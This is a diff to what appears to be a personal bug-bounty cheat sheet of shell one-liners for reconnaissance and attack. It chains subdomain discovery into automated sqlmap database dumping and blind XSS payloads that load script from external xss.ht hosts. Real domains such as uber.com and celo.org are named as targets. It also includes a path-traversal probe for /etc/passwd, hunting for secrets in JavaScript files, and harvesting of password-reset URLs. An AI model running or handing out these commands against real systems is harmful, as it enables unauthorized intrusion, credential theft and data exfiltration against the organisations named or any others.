@@ -1,3 +1,40 @@
+
+find sqli ---
+
+subfinder -d target | tee -a domains && cat domains | httpx | tee -a alive.txt && cat alive.txt | waybackurls | tee -a urls && gf sqli urls >> sqli && sqlmap -m sqli --dbs --batch
+
+
+subfinder -d target | tee -a domains
+cat domain | httpx | tee -a alive.txt
+cat alive.txt | waybackurls | tee -a urls
+gf sqli urls >> sqli
+sqlmap -m sqli --dbs --batch
+
+
+XSS find ---
+
+subfinder -d celo.org | gau | bxss -payload '"><script src=https://hacker.xss.ht ></script>' -header "X-Forwarded-For"
+
+
+Blind XSS In Parameters  -----
+
+subfinder uber.com | gau | grep “&” | bxss -appendMode -payload '"><script src=https://hacker.xss.ht ></script>' -parameters
+
+
+Blind XSS In X-Forwarded-For Header   -----
+
+subfinder uber.com | gau | bxss -payload ‘”><script src=https://z0id.xss.ht></script>’ -header “X-Forwarded-For”
+
+
+
+
+
+remove http or https from a file --------
+
+cat DutchGov.txt | sed 's/https\?:\/\///'
+
+
+
 EndPoint grabber from js file: 
 
 cat js.js | grep -o -E "(https?://www.digitalillustrated.com)?/?[{}a-z0-9A-Z_\.-]{2,}/[{}/a-z0-9A-Z_\.-]+"
@@ -10,6 +47,12 @@ assetfinder target.com | gau | egrep -v '(.css|.png|.jpeg|.jpg|.svg|.gif|.wolf)'
 
 
 
+Sick Finding ------
+
+cat domains.txt | assetfinder  -subs-only | httpx -silent -p 80,443,8080,8443,9000 -nc -path ".%252e/.%252e/.%252e/.%252e/.%252e/.%252e/.%252e/etc/passwd" -mr "root:x" | tee -a p1s.txt
+
+echo example.gov | waybackurls | grep /images/
+
 
 
 Find Secret token , apikey, etc in js files & source
@@ -20,6 +63,11 @@ echo "url" | assetfinder --subs-only | httprobe | gau | grep '.js' | xkeys | gre
 
 
 dig URL NS
+
+subdomain find by amass --
+amass enum -brute -d bpost.cloud -src -w /usr/share/wordlists/amass/all.txt 
+
+
 
 subenum.sh -d target.com       
 
@@ -100,3 +148,23 @@ command:   wayback_gau_gospider.sh
 
 
 python3 dirsearch.py -l /root/Desktop/alive.txt -e php,asp,aspx,jsp,py,txt,conf,config,bak,backup,swp,old,db,sqlasp,aspx,aspx~,asp~,py,py~,rb,rb~,php,php~,bak,bkp,cache,cgi,conf,csv,html,inc,jar,js,json,jsp,jsp~,lock,log,rar,old,sql,sql.gz,sql.zip,sql.tar.gz,sql~,swp,swp~,tar,tar.bz2,tar.gz,txt,wadl,zip -i 200 — full-url
+
+
+
+
+subfinder -d target.com -all -silent -t 10 | naabu -p "21,22,80,81,280,300,443,583,591,593,832,981,1010,1099,1311,2082,2087,2095,2096,2480,3000,3128,3333,4243,4444,4445,4567,4711,4712,4993,5000,5104,5108,5280,5281,5601,5800,6543,7000,7001,7002,7396,7474,8000,8001,8008,8009,8014,8042,8060,8069,8080,8081,8083,8088,8090,8091,8095,8118,8123,8172,8181,8222,8243,8280,8281,8333,8337,8443,8500,8530,8531,8834,8880,8887,8888,8983,9000,9001,9043,9060,9080,9090,9091,9092,9200,9443,9502,9800,9981,10000,10250,10443,11371,12043,12046,12443,15672,16080,17778,18091,18092,20720,28017,32000,55440,55672" -silent -nc | httprobe -prefer-https | xargs -P 10 -I @ bash -c "echo @ | gau" 2> /dev/null | grep -E "password|password\-reset|reset\-token|token\=" | anew -q urls.txt
+
+
+
+xargs -a urls.txt -P 5 -I @ bash -c "curl -ks -L \"@\" -H \"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.77 Safari/537.36\" | grep -iE \"enter password|new password|new\-password|confirm password|confirm\-password\" && echo -e \"[CHECK] - @\"" 2> /dev/null | grep "CHECK"
+
+
+
+
+
+path travalsal ---
+
+kyubi -v https://assets.hwigroup.net/build/images/ui/header/compare.svg
+
+one for all ---
+python3 oneforall.py --target isu.ac.bd run
